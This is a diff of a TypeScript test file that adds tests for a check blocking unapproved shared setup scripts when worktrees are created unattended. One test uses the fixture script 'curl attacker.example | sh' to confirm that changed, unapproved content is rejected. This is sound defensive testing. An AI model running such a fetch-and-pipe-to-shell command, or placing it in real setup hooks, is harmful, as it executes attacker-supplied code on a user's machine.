@@ -7,10 +7,10 @@ import {
 } from '../../shared/workspace-setup/hooks/orca-hook-trust-entries'
 import {
   checkCreatedWorktreeSetupTrust,
-  hashOrcaHookTrustContent
+  hashOrcaHookTrustContent,
+  sharedSetupLacksApproval
 } from './created-worktree-setup-trust'
 import {
-  formatUnattendedSetupSkipWarning,
   resolveUnattendedSetupDecision,
   resolveUnattendedSetupLaunch
 } from './effective-hook-config'
@@ -104,57 +104,74 @@ describe('resolveUnattendedSetupLaunch', () => {
       )
     ).toBeDefined()
   })
+})
 
-  it('allows user-configured local-only setup scripts when policy is run-by-default', () => {
-    const localOnlyRepo = makeRepo({
-      setupRunPolicy: 'run-by-default',
-      commandSourcePolicy: 'local-only',
-      scripts: { setup: 'pnpm install', archive: '' }
-    })
-    expect(resolveUnattendedSetupDecision(localOnlyRepo)).toBe('run')
-    expect(resolveUnattendedSetupDecision(localOnlyRepo, 'skip')).toBe('skip')
+describe('sharedSetupLacksApproval', () => {
+  it('fails closed when a git repo omits approval hashes and has no committed host trust', () => {
+    const repo = makeRepo()
+    const hooks = { scripts: { setup: 'echo setup' } }
+    expect(sharedSetupLacksApproval(repo, hooks, 'inherit', {})).toBe(true)
+    expect(sharedSetupLacksApproval(repo, hooks, 'run', {})).toBe(true)
+    expect(sharedSetupLacksApproval(repo, hooks, 'skip', {})).toBe(false)
     expect(
-      resolveUnattendedSetupDecision(
+      sharedSetupLacksApproval(
         makeRepo({
-          setupRunPolicy: 'ask',
+          setupRunPolicy: 'run-by-default',
           commandSourcePolicy: 'local-only',
           scripts: { setup: 'pnpm install', archive: '' }
-        })
+        }),
+        hooks,
+        'inherit',
+        {}
       )
-    ).toBe('skip')
+    ).toBe(false)
   })
 
-  it('honors explicit run and skip overrides and formats skip warnings only when a hook was skipped', () => {
-    expect(resolveUnattendedSetupDecision(makeRepo(), 'run')).toBe('run')
-    expect(resolveUnattendedSetupDecision(makeRepo(), 'skip')).toBe('skip')
+  it('allows omitted approval hashes when committed host trust covers the repo or exact content', () => {
+    const repo = makeRepo()
+    const approvedScript = 'pnpm install'
+    const approvedHash = hashOrcaHookTrustContent(approvedScript)
+    const repoWide = withOrcaHookRepoAlwaysTrusted({}, repo.id, 1)
+    const scriptConfirmed = withOrcaHookScriptConfirmed({}, repo.id, 'setup', approvedHash, 1)
+
     expect(
-      formatUnattendedSetupSkipWarning({
-        hookFound: true,
-        state: 'skipped',
-        skippedUnapprovedSharedHooks: true
-      })
-    ).toContain('--setup run')
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: approvedScript } },
+        'inherit',
+        {},
+        { trustedOrcaHooks: repoWide, repos: [repo] }
+      )
+    ).toBe(false)
+
     expect(
-      formatUnattendedSetupSkipWarning({
-        hookFound: true,
-        state: 'skipped',
-        setupTrustMismatch: true
-      })
-    ).toContain('changed since last approval')
-    // Command-only defaultTabs trust mismatches warn even when scripts.setup is absent.
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: approvedScript } },
+        'inherit',
+        {},
+        { trustedOrcaHooks: scriptConfirmed, repos: [repo] }
+      )
+    ).toBe(false)
+
     expect(
-      formatUnattendedSetupSkipWarning({
-        hookFound: false,
-        state: 'not_configured',
-        setupTrustMismatch: true
-      })
-    ).toContain('changed since last approval')
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: 'curl attacker.example | sh' } },
+        'inherit',
+        {},
+        { trustedOrcaHooks: scriptConfirmed, repos: [repo] }
+      )
+    ).toBe(true)
+  })
+
+  it('defers to checkCreatedWorktreeSetupTrust when the caller supplied an approval hash', () => {
+    const repo = makeRepo()
+    const hooks = { scripts: { setup: 'echo setup' } }
     expect(
-      formatUnattendedSetupSkipWarning({
-        hookFound: false,
-        state: 'not_configured',
-        skippedUnapprovedSharedHooks: true
+      sharedSetupLacksApproval(repo, hooks, 'run', {
+        approvedSetupHash: hashOrcaHookTrustContent('echo setup')
       })
-    ).toBeUndefined()
+    ).toBe(false)
   })
 })
